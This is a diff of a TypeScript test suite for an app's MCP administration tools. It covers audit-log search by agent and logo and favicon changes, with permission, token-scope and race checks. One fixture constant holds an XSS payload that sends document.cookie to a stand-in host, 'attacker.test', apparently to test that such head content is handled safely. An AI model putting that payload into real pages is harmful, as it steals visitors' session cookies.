@@ -1,15 +1,17 @@
 import type { AuditEvent } from '@prisma/client'
 import { randomUUID } from 'node:crypto'
+import { Readable } from 'node:stream'
 import { beforeEach, describe, expect, it, vi } from 'vitest'
 
 import { type AuditContext, auditContext } from '@/lib/audit/context'
 import { DEFAULT_CONFIG, type FlareConfig } from '@/lib/config'
+import { faviconVersion } from '@/lib/customization/favicon'
 import {
   type CustomizationState,
   DEFAULT_APPEARANCE,
   customizationSchema,
 } from '@/lib/customization/schema'
-import { transitionAppearance } from '@/lib/customization/state'
+import { lockSettings } from '@/lib/database/locks'
 import { type EmailConfig, emailConfigSchema } from '@/lib/email/schema'
 import type { AgentPrincipal } from '@/lib/mcp/auth'
 import { TOOL_CATALOG, type ToolName } from '@/lib/mcp/catalog'
@@ -22,14 +24,26 @@ import {
   assertAllowlisted,
   settingsPatchFor,
 } from '@/lib/mcp/tools/instance'
-import { keepLogos } from '@/lib/mcp/tools/instance-appearance'
 import { EMAIL_PATHS, mergeEmailChanges } from '@/lib/mcp/tools/instance-email'
 import { hasPermission } from '@/lib/permissions/catalog'
 
-// The tools through the real MCP server and the real settings patch, with
-// the database stood in for by a transaction that answers what each test
-// saved. Whatever a call writes is recorded, so a refusal can be shown to
-// have written nothing.
+/** A file of the library, as far as a logo or favicon made from it looks. */
+type StoredFile = {
+  id: string
+  userId: string
+  urlPath: string
+  name: string
+  mimeType: string
+  size: number
+  path: string
+  visibility: 'PUBLIC' | 'PRIVATE'
+  password: string | null
+}
+
+// The tools through the real MCP server, the real settings patch and the
+// real appearance and favicon stores, with the database stood in for by a
+// transaction that answers what each test saved. Whatever a call writes is
+// recorded, so a refusal can be shown to have written nothing.
 const state = vi.hoisted(() => ({
   config: undefined as unknown as FlareConfig,
   everyone: [] as string[],
@@ -40,7 +54,18 @@ const state = vi.hoisted(() => ({
   applied: [] as unknown[],
   inviteWrites: [] as boolean[],
   emailSaves: [] as { document: EmailConfig; options: unknown }[],
-  appearanceSaves: [] as unknown[],
+  /** The whole settings, each time they were written. */
+  saved: [] as FlareConfig[],
+  /** The token the call is made with, as the saving transaction finds it. */
+  token: null as {
+    scopes: string[]
+    revokedAt: Date | null
+    expiresAt: Date | null
+  } | null,
+  files: [] as StoredFile[],
+  /** What storage holds, by path, and the paths queued for deletion. */
+  objects: new Map<string, Buffer>(),
+  deletions: [] as string[],
   audit: [] as AuditEvent[],
 }))
 const mocks = vi.hoisted(() => ({
@@ -56,10 +81,26 @@ const mocks = vi.hoisted(() => ({
 const tx = vi.hoisted(() => ({
   config: {
     findUnique: async () => ({ value: state.config }),
+    upsert: async ({ update }: { update: { value: FlareConfig } }) => {
+      state.saved.push(update.value)
+      state.config = update.value
+    },
   },
   role: {
     findUnique: async () => ({ permissions: state.everyone }),
   },
+  apiToken: { findUnique: async () => state.token },
+  storageDeletion: {
+    create: async ({ data }: { data: { path: string } }) =>
+      void state.deletions.push(data.path),
+  },
+  // A token's row is held, and a chosen image is read again as it is now.
+  $queryRaw: async (sql: readonly string[], ...values: unknown[]) =>
+    sql.join('').includes('FROM "File"')
+      ? state.files.filter(
+          ({ id, userId }) => id === values[0] && userId === values[1]
+        )
+      : [],
 }))
 
 vi.mock('@/lib/database/prisma', () => ({
@@ -67,20 +108,50 @@ vi.mock('@/lib/database/prisma', () => ({
     $transaction: (run: (client: unknown) => unknown) => run(tx),
     auditEvent: { findMany: mocks.findMany, count: mocks.count },
     role: tx.role,
+    file: {
+      findUnique: async ({
+        where,
+      }: {
+        where: { id?: string; urlPath?: string }
+      }) =>
+        state.files.find(({ id, urlPath }) =>
+          where.id === undefined ? urlPath === where.urlPath : id === where.id
+        ) ?? null,
+    },
+    user: { findUnique: async () => null },
   },
+}))
+vi.mock('@/lib/storage', async (importOriginal) => ({
+  ...(await importOriginal<typeof import('@/lib/storage')>()),
+  getStorageProvider: async () => ({
+    kind: 'local',
+    target: { provider: 'local' },
+    getFileStream: async (
+      path: string,
+      { start, end }: { start: number; end: number }
+    ) => Readable.from([state.objects.get(path)!.subarray(start, end + 1)]),
+    uploadFile: async (bytes: Buffer, path: string) =>
+      void state.objects.set(path, bytes),
+    getFileSize: async (path: string) => state.objects.get(path)!.length,
+    deleteFile: async (path: string) => void state.objects.delete(path),
+  }),
 }))
 vi.mock('@/lib/database/locks', () => ({
   lockRoleChanges: vi.fn(),
   lockSettings: vi.fn(),
 }))
-vi.mock('@/lib/config', async (importOriginal) => ({
-  ...(await importOriginal<typeof import('@/lib/config')>()),
-  getConfig: async () => state.config,
-  applyConfigUpdate: async (_tx: unknown, update: unknown) => {
-    state.applied.push(update)
-    return state.config
-  },
-}))
+vi.mock('@/lib/config', async (importOriginal) => {
+  const real = await importOriginal<typeof import('@/lib/config')>()
+  const { applyConfigUpdate } = real
+  return {
+    ...real,
+    getConfig: async () => state.config,
+    applyConfigUpdate: (...args: Parameters<typeof applyConfigUpdate>) => {
+      state.applied.push(args[1])
+      return applyConfigUpdate(...args)
+    },
+  }
+})
 vi.mock('@/lib/permissions/server', async (importOriginal) => ({
   ...(await importOriginal<typeof import('@/lib/permissions/server')>()),
   getUserAccess: async () => ({ roles: [], permissions: state.permissions }),
@@ -143,24 +214,6 @@ vi.mock('@/lib/email/admin', async (importOriginal) => ({
   emailPolicyImpact: mocks.impact,
   testSavedEmailSettings: mocks.test,
 }))
-vi.mock('@/lib/customization/store', () => ({
-  saveAppearance: async (
-    command: never,
-    options: {
-      check?: (a: CustomizationState, b: CustomizationState) => void
-    } = {}
-  ) => {
-    const current = state.config.settings.customization
-    const next = transitionAppearance(current, command)
-    options.check?.(current, next)
-    state.appearanceSaves.push(command)
-    state.config = {
-      ...state.config,
-      settings: { ...state.config.settings, customization: next },
-    }
-    return next
-  },
-}))
 vi.mock('@/lib/audit/page', async (importOriginal) => ({
   ...(await importOriginal<typeof import('@/lib/audit/page')>()),
   auditPage: mocks.auditPage,
@@ -179,11 +232,14 @@ const SECRETS = {
 }
 const CUSTOM_HEAD =
   '<script>fetch("https://attacker.test/" + document.cookie)</script>'
-const PNG = (marker: string) =>
-  `data:image/png;base64,${Buffer.concat([
+const pngBytes = (marker: string) =>
+  Buffer.concat([
     Buffer.from('\x89PNG\r\n\x1a\n', 'latin1'),
     Buffer.from(marker),
-  ]).toString('base64')}`
+  ])
+/** The same image as the studio saves a logo. */
+const PNG = (marker: string) =>
+  `data:image/png;base64,${pngBytes(marker).toString('base64')}`
 
 function savedConfig(): FlareConfig {
   const config = structuredClone(DEFAULT_CONFIG)
@@ -251,6 +307,7 @@ function principal(
   scopes: readonly string[] = ['admin:read', 'admin:settings']
 ): AgentPrincipal {
   state.permissions = [...permissions]
+  state.token = { scopes: [...scopes, 'mcp'], revokedAt: null, expiresAt: null }
   return {
     user: {
       // Each its own account, so the administration write limit never adds up.
@@ -341,12 +398,12 @@ async function call(
 /** Refused by the tool's input schema, before any of its code ran. */
 const SCHEMA = 'Input validation error'
 
-/** Nothing reached a write: not the settings, the invite switch, email or the studio. */
+/** Nothing reached a write: not the settings, with the studio and the favicon among them, the invite switch or email. */
 function nothingWritten() {
   expect(state.applied).toEqual([])
+  expect(state.saved).toEqual([])
   expect(state.inviteWrites).toEqual([])
   expect(state.emailSaves).toEqual([])
-  expect(state.appearanceSaves).toEqual([])
 }
 
 beforeEach(() => {
@@ -360,7 +417,10 @@ beforeEach(() => {
   state.applied = []
   state.inviteWrites = []
   state.emailSaves = []
-  state.appearanceSaves = []
+  state.saved = []
+  state.files = []
+  state.objects = new Map()
+  state.deletions = []
   mocks.inviteFails = null
   mocks.actor.mockResolvedValue({ roles: [], permissions: [] })
   mocks.impact.mockResolvedValue({ unverifiedUsers: 3, affectedUsers: 2 })
@@ -368,19 +428,26 @@ beforeEach(() => {
 })
 
 describe('the instance tools and their catalog rows', () => {
-  it('define the six tools, each with a strict input', () => {
+  it('define the nine tools, each with a strict input', () => {
     for (const name of [
       'get_instance_settings',
+      'get_instance_status',
       'search_audit_log',
       'update_instance_settings',
+      'manage_search_index',
       'update_email_settings',
       'send_test_email',
+      'retry_emails',
       'update_instance_appearance',
     ]) {
       expect(TOOL_CATALOG[name as ToolName]).toBeDefined()
+      const { error } = definition(name).input.safeParse({
+        unknown_argument: true,
+      })
       expect(
-        definition(name).input.safeParse({ unknown_argument: true }).success
-      ).toBe(false)
+        error?.issues.map(({ code }) => code),
+        name
+      ).toContain('unrecognized_keys')
     }
   })
 })
@@ -495,7 +562,16 @@ describe('search_audit_log', () => {
     method: 'PATCH',
     route: '/api/settings',
     status: 200,
+    via: null,
     details: { changed: ['storage'] },
+  })
+  const page = (...events: AuditEvent[]) => ({
+    events,
+    total: events.length,
+    page: 1,
+    limit: 25,
+    pages: 1,
+    filters: { categories: ['mcp', 'settings'], actions: [] },
   })
 
   it('passes the filters the audit route reads, and pages by the last event', async () => {
@@ -561,6 +637,73 @@ describe('search_audit_log', () => {
         { createdAt: new Date('2026-11-01T10:00:00Z'), id: { lt: 'a' } },
       ],
     })
+  })
+
+  it('finds what every agent did, or what one of them did, on each page', async () => {
+    mocks.auditPage.mockResolvedValue(page())
+    const asked = async (args: object) => {
+      expect((await call('search_audit_log', args)).refused).toBe(false)
+      const { via, agent } = mocks.auditPage.mock.lastCall![0]
+      return { via, agent }
+    }
+    expect(await asked({})).toEqual({})
+    expect(await asked({ agents_only: false })).toEqual({})
+    expect(await asked({ agents_only: true })).toEqual({ via: 'mcp' })
+    expect(await asked({ agent: 'Claude Code' })).toEqual({
+      agent: 'Claude Code',
+    })
+    expect(await asked({ agents_only: true, agent: 'Claude Code' })).toEqual({
+      via: 'mcp',
+      agent: 'Claude Code',
+    })
+
+    const last = event('a', '2026-11-01T10:00:00Z')
+    mocks.auditPage.mockResolvedValue({ ...page(last), total: 2, limit: 1 })
+    const first = await call('search_audit_log', {
+      agent: 'Claude Code',
+      limit: 1,
+    })
+    mocks.findMany.mockResolvedValue([])
+    mocks.count.mockResolvedValue(2)
+    await call('search_audit_log', {
+      agent: 'Claude Code',
+      limit: 1,
+      cursor: first.structured.next_cursor,
+    })
+    expect(mocks.findMany.mock.lastCall![0].where.AND[0]).toEqual({
+      via: 'mcp',
+      details: { path: ['agent'], equals: 'Claude Code' },
+    })
+  })
+
+  it('names the agent and the tool of what came through MCP, apart from the details', async () => {
+    const at = '2026-11-01T10:00:00Z'
+    mocks.auditPage.mockResolvedValue(
+      page(
+        {
+          ...event('a', at),
+          via: 'mcp',
+          details: { agent: 'Claude Code', tool: 'upload_file', size: 3 },
+        },
+        // Recorded before events named their agent, and with nothing else.
+        { ...event('b', at), via: 'mcp', details: {} },
+        event('c', at)
+      )
+    )
+    const { events } = (await call('search_audit_log', {}))
+      .structured as unknown as { events: Record<string, unknown>[] }
+    expect(events[0]).toMatchObject({
+      agent: 'Claude Code',
+      tool: 'upload_file',
+    })
+    expect(events[0].details).toEqual({ size: 3 })
+    // The person it acted for is still the actor.
+    expect(events[0].actor).toEqual(events[2].actor)
+    expect(events[1].agent).toBe('unknown')
+    expect(events[1]).not.toHaveProperty('tool')
+    expect(events[1]).not.toHaveProperty('details')
+    expect(events[2]).not.toHaveProperty('agent')
+    expect(events[2].details).toEqual({ changed: ['storage'] })
   })
 
   it('refuses more than 100 a page, a bad cursor and dates without a zone', async () => {
@@ -1220,104 +1363,385 @@ describe('update_instance_appearance', () => {
     nothingWritten()
   })
 
-  it('refuses a publish that would put a draft logo live', async () => {
+  it('takes a logo along in every command, as the studio does', async () => {
     withStudio({
       draft: {
         ...studio().published,
         brand: { ...studio().published.brand, logoDark: PNG('draft-dark') },
       },
     })
-    const answer = await call('update_instance_appearance', {
-      action: 'publish',
-      brand: { name: 'Files' },
-    })
-    expect(answer).toMatchObject({ refused: true, outcome: 'denied' })
-    expect(answer.text).toContain('live logo')
-    expect(studio().published.brand.logoDark).toBe('')
-    // A save keeps that draft's logo and is allowed.
-    expect(
-      (
-        await call('update_instance_appearance', {
-          action: 'save',
-          brand: { name: 'Files' },
-        })
-      ).refused
-    ).toBe(false)
+    const run = async (args: object) => {
+      const answer = await call('update_instance_appearance', args)
+      expect(answer.refused, JSON.stringify(args)).toBe(false)
+      expect(JSON.stringify(answer.structured)).not.toContain('data:image')
+    }
+    // A theme goes back to its defaults, live and in the draft.
+    await run({ action: 'reset_theme' })
+    expect(studio().published.brand.logoLight).toBe(PNG('live-light'))
     expect(studio().draft!.brand.logoDark).toBe(PNG('draft-dark'))
-  })
-
-  it('refuses a discard that would drop a draft logo', async () => {
+    // A publish puts the draft's logo live, whatever else it changes.
+    await run({ action: 'publish', brand: { name: 'Files' } })
+    expect(studio().published.brand).toMatchObject({
+      name: 'Files',
+      logoLight: PNG('live-light'),
+      logoDark: PNG('draft-dark'),
+    })
+    // A restore brings back the appearance as it was, logos included.
+    await run({ action: 'restore' })
+    expect(studio().published.brand).toMatchObject({
+      name: DEFAULT_APPEARANCE.brand.name,
+      logoDark: '',
+    })
     withStudio({
       draft: {
         ...studio().published,
         brand: { ...studio().published.brand, logoLight: PNG('draft-light') },
       },
     })
-    const answer = await call('update_instance_appearance', {
-      action: 'discard',
-    })
-    expect(answer).toMatchObject({ refused: true, outcome: 'denied' })
-    expect(studio().draft).not.toBeNull()
+    await run({ action: 'discard' })
+    expect(studio().draft).toBeNull()
+    expect(studio().published.brand.logoLight).toBe(PNG('live-light'))
   })
 
-  it('refuses a restore that would bring back another logo', async () => {
-    // The earlier appearance has no logo; the live one has.
-    const answer = await call('update_instance_appearance', {
-      action: 'restore',
-    })
-    expect(answer).toMatchObject({ refused: true, outcome: 'denied' })
-    expect(studio().published.brand.logoLight).toBe(PNG('live-light'))
-    // With the same logos, restore and discard go ahead.
-    withStudio({
-      previous: {
-        ...DEFAULT_APPEARANCE,
-        brand: {
-          ...DEFAULT_APPEARANCE.brand,
-          name: 'Old',
-          logoLight: PNG('live-light'),
-        },
-      },
+  it('turns on the line about AI agents, which is off until somebody does', async () => {
+    const before = await call('get_instance_settings', {
+      sections: ['appearance'],
     })
     expect(
-      (await call('update_instance_appearance', { action: 'restore' })).refused
+      before.structured.settings.appearance.published.sharing.show_agent
     ).toBe(false)
-    expect(studio().published.brand.name).toBe('Old')
-  })
-
-  it('resets the theme and never touches a logo', async () => {
-    withStudio({
-      draft: {
-        ...studio().published,
-        brand: { ...studio().published.brand, logoDark: PNG('draft-dark') },
-      },
-    })
     const answer = await call('update_instance_appearance', {
-      action: 'reset_theme',
+      action: 'publish',
+      sharing: { show_agent: true },
     })
-    expect(answer.refused).toBe(false)
-    expect(studio().published.brand.logoLight).toBe(PNG('live-light'))
-    expect(studio().draft!.brand.logoDark).toBe(PNG('draft-dark'))
+    expect(answer.structured.published.sharing.show_agent).toBe(true)
+    expect(studio().published.sharing).toEqual({
+      ...DEFAULT_APPEARANCE.sharing,
+      showAgent: true,
+    })
   })
 
-  it('holds the logos for any state a command leaves', () => {
-    const current = studio()
-    const changed = (brand: object) => ({
-      ...current,
-      published: {
-        ...current.published,
-        brand: { ...current.published.brand, ...brand },
+  // What a logo and the favicon have in common: each is a copy of an image in
+  // the account's library that every visitor sees.
+  const CHOICES = [
+    [
+      'a logo',
+      (file: string | null) => ({
+        action: 'publish',
+        brand: { logo_dark_file: file },
+      }),
+    ],
+    [
+      'the favicon',
+      (file: string | null) => ({ action: 'set_favicon', favicon_file: file }),
+    ],
+  ] as const
+
+  /** A designer with an image in the library, and what the connection may do with files. */
+  function designer(
+    file: Partial<StoredFile> = {},
+    fileScopes: readonly string[] = ['files:content']
+  ) {
+    const who = principal(
+      [...EVERY_PERMISSION, 'files.read', 'files.share'],
+      ['admin:read', 'admin:settings', ...fileScopes]
+    )
+    const contents = pngBytes('mark')
+    state.objects = new Map([['uploads/mark', contents]])
+    state.files = [
+      {
+        id: 'mark',
+        userId: who.user.id,
+        urlPath: '/admin/mark.png',
+        name: 'mark.png',
+        mimeType: 'image/png',
+        size: contents.length / 1024 / 1024,
+        path: 'uploads/mark',
+        visibility: 'PUBLIC',
+        password: null,
+        ...file,
+      },
+    ]
+    return who
+  }
+
+  it('copies images of the account into the draft as logos, and null takes one out', async () => {
+    const who = designer()
+    const live = studio().published
+    const answer = await call(
+      'update_instance_appearance',
+      {
+        action: 'save',
+        brand: {
+          name: 'Files',
+          logo_light_file: null,
+          logo_dark_file: 'https://flare.test/admin/mark.png',
+        },
+      },
+      who
+    )
+    expect(answer.refused).toBe(false)
+    expect(studio().draft).toEqual({
+      ...live,
+      brand: {
+        ...live.brand,
+        name: 'Files',
+        logoLight: '',
+        logoDark: PNG('mark'),
       },
     })
-    expect(() => keepLogos(current, changed({ name: 'x' }))).not.toThrow()
-    expect(() => keepLogos(current, changed({ logoLight: '' }))).toThrow(
-      'live logo'
+    // The answer says only which logos there are.
+    expect(answer.structured.draft.brand).toMatchObject({
+      logo_light_set: false,
+      logo_dark_set: true,
+    })
+    expect(answer.text).not.toContain('data:image')
+    // Visitors see the old one until the draft is published.
+    expect(studio().published).toEqual(live)
+    await call('update_instance_appearance', { action: 'publish' }, who)
+    expect(studio().published.brand).toMatchObject({
+      logoLight: '',
+      logoDark: PNG('mark'),
+    })
+  })
+
+  it('makes an image of the account the favicon at once, beside the studio, and null removes it', async () => {
+    const before = structuredClone(studio())
+    const set = await call(
+      'update_instance_appearance',
+      { action: 'set_favicon', favicon_file: 'mark' },
+      designer()
     )
-    expect(() =>
-      keepLogos(current, {
-        ...current,
-        draft: changed({ logoDark: PNG('d') }).published,
+    expect(set).toMatchObject({ refused: false, target: 'set_favicon' })
+    expect(set.structured).toMatchObject({
+      action: 'set_favicon',
+      favicon_set: true,
+      revision: 4,
+    })
+    const version = faviconVersion(state.config.settings.appearance.favicon)
+    const object = `uploads/favicons/${version}.png`
+    expect(state.objects.get(object)).toEqual(pngBytes('mark'))
+    expect(studio()).toEqual(before)
+    const removed = await call('update_instance_appearance', {
+      action: 'set_favicon',
+      favicon_file: null,
+    })
+    expect(removed.structured.favicon_set).toBe(false)
+    expect(state.config.settings.appearance.favicon).toBeNull()
+    expect(state.deletions).toEqual([object])
+  })
+
+  it('takes a favicon with set_favicon alone, and no other change beside it', async () => {
+    for (const args of [
+      { action: 'set_favicon' },
+      { action: 'publish', favicon_file: 'mark' },
+      { action: 'save', brand: { name: 'Files' }, favicon_file: null },
+    ])
+      expect(
+        (await call('update_instance_appearance', args, designer())).text
+      ).toContain('`favicon_file` goes with the action `set_favicon`')
+    expect(
+      (
+        await call('update_instance_appearance', {
+          action: 'set_favicon',
+          favicon_file: null,
+          brand: { name: 'Files' },
+        })
+      ).text
+    ).toContain('takes no changes')
+    // A revision could not keep it from replacing a newer favicon.
+    expect(
+      (
+        await call(
+          'update_instance_appearance',
+          { action: 'set_favicon', favicon_file: null, revision: 0 },
+          designer()
+        )
+      ).text
+    ).toContain('`revision`')
+    nothingWritten()
+  })
+
+  it.each(CHOICES)(
+    'reads an image for %s only for a connection that may read files, and removes one for any',
+    async (_what, choose) => {
+      const refused = await call(
+        'update_instance_appearance',
+        choose('mark'),
+        designer({}, [])
+      )
+      expect(refused).toMatchObject({ refused: true, outcome: 'denied' })
+      expect(refused.text).toContain('"Read file contents" (files:content)')
+      nothingWritten()
+      expect(
+        (
+          await call(
+            'update_instance_appearance',
+            choose(null),
+            designer({}, [])
+          )
+        ).refused
+      ).toBe(false)
+    }
+  )
+
+  it.each(
+    CHOICES.flatMap(([what, choose]) => [
+      [what, 'is private', { visibility: 'PRIVATE' as const }, choose] as const,
+      [what, 'has a password', { password: 'a-hash' }, choose] as const,
+    ])
+  )(
+    'makes %s of an image that %s only with Change sharing',
+    async (_what, _why, hidden, choose) => {
+      const refused = await call(
+        'update_instance_appearance',
+        choose('mark'),
+        designer(hidden)
+      )
+      expect(refused).toMatchObject({ refused: true, outcome: 'denied' })
+      expect(refused.text).toContain('"Change sharing" (files:share)')
+      nothingWritten()
+      expect(
+        (
+          await call(
+            'update_instance_appearance',
+            choose('mark'),
+            designer(hidden, ['files:content', 'files:share'])
+          )
+        ).refused
+      ).toBe(false)
+    }
+  )
+
+  it.each([
+    [
+      'a GIF as a logo',
+      0,
+      { mimeType: 'image/gif' },
+      'A logo is a PNG, JPEG or WebP image of at most 256 KB.',
+    ],
+    [
+      'a logo over 256 KB',
+      0,
+      { size: 0.26 },
+      'A logo is a PNG, JPEG or WebP image of at most 256 KB.',
+    ],
+    [
+      'a JPEG as the favicon',
+      1,
+      { mimeType: 'image/jpeg' },
+      'A favicon is a PNG image of at most 1 MB.',
+    ],
+    [
+      'a favicon over 1 MB',
+      1,
+      { size: 1.1 },
+      'A favicon is a PNG image of at most 1 MB.',
+    ],
+    [
+      "somebody else's image",
+      0,
+      { userId: 'somebody-else' },
+      'No file of this account matches "mark".',
+    ],
+  ])('refuses %s', async (_what, choice, file, words) => {
+    const answer = await call(
+      'update_instance_appearance',
+      CHOICES[choice][1]('mark'),
+      designer(file)
+    )
+    expect(answer.refused).toBe(true)
+    expect(answer.text).toContain(words)
+    nothingWritten()
+  })
+
+  describe('the last check, in the transaction that saves', () => {
+    /** What somebody else saves while the call waits for the settings lock. */
+    const meanwhile = (change: () => void) =>
+      vi.mocked(lockSettings).mockImplementationOnce(async () => change())
+
+    it.each([
+      { action: 'save', brand: { name: 'Files' } },
+      { action: 'publish', brand: { name: 'Files' } },
+      { action: 'restore' },
+      { action: 'discard' },
+      { action: 'reset_theme' },
+      { action: 'set_favicon', favicon_file: null },
+    ])(
+      'saves nothing for $action once the role or the token lost its access',
+      async (args) => {
+        const refused = async (change: () => void) => {
+          meanwhile(change)
+          const answer = await call('update_instance_appearance', args)
+          expect(answer).toMatchObject({ refused: true, outcome: 'denied' })
+          expect(state.saved).toEqual([])
+          return answer.text
+        }
+        expect(await refused(() => (state.permissions = []))).toContain(
+          'stopped holding appearance.manage'
+        )
+        const ended = 'lost the access this call needs'
+        expect(
+          await refused(() => (state.token!.scopes = ['mcp', 'admin:read']))
+        ).toContain(ended)
+        expect(
+          await refused(() => (state.token!.revokedAt = new Date()))
+        ).toContain(ended)
+        expect(await refused(() => (state.token = null))).toContain(ended)
+        const settings = savedConfig()
+        settings.settings.general.mcp.administration = false
+        expect(await refused(() => (state.config = settings))).toContain(ended)
+      }
+    )
+
+    it.each(CHOICES)(
+      'uses no image for %s that was hidden or deleted while it was read',
+      async (_what, choose) => {
+        const refused = async (change: () => void) => {
+          const who = designer()
+          meanwhile(change)
+          const answer = await call(
+            'update_instance_appearance',
+            choose('mark'),
+            who
+          )
+          expect(answer.refused).toBe(true)
+          expect(state.saved).toEqual([])
+          // The copy a favicon is served from goes with the refusal.
+          expect([...state.objects.keys()]).toEqual(['uploads/mark'])
+          return answer
+        }
+        const hidden = await refused(
+          () => (state.files[0].visibility = 'PRIVATE')
+        )
+        expect(hidden.outcome).toBe('denied')
+        expect(hidden.text).toContain(
+          'It was hidden while the call was running'
+        )
+        const deleted = await refused(() => (state.files = []))
+        expect(deleted.text).toContain('was deleted or is being changed')
+        // What reading it needed is asked again as well.
+        const demoted = await refused(
+          () => (state.permissions = [...EVERY_PERMISSION])
+        )
+        expect(demoted.text).toContain('stopped holding files.read')
+      }
+    )
+
+    it('says which revision the appearance is at when somebody else saved it first', async () => {
+      const theirs = savedConfig()
+      theirs.settings.customization.revision = 5
+      meanwhile(() => (state.config = theirs))
+      const answer = await call('update_instance_appearance', {
+        action: 'publish',
+        brand: { name: 'Files' },
       })
-    ).toThrow("draft's logo")
+      expect(answer.refused).toBe(true)
+      expect(answer.text).toContain(
+        'the appearance changed while this call ran (it is now at revision 5)'
+      )
+      nothingWritten()
+    })
   })
 
   it('refuses a stale revision and changes outside save and publish', async () => {
